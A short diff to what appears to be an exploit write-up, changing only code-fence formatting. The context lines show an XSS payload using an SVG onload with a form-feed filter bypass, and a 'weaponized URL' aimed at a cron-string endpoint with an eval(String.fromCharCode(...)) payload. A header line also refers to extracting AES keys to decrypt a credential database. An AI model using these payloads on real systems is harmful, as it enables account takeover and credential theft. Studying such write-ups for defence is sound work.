@@ -32,7 +32,7 @@ AES keys → offline decryption of entire credential DB.
 
 3. **Craft XSS trigger** — SVG `onload` w/ newline-encoded whitespace bypass:
 
-   ```
+   ```text
    0+0+1+/<svg%0Conload=print()>+*+SAT+*
    ```
 
@@ -46,7 +46,7 @@ AES keys → offline decryption of entire credential DB.
 
 5. **Assemble weaponized URL:**
 
-   ```
+   ```text
    https://target.example.com:10001/framework/cron/action/humanize?cronString=0+0+1+/<svg%0Conload=eval(String.fromCharCode(<ENCODED>))>+*+SAT+*
    ```
 
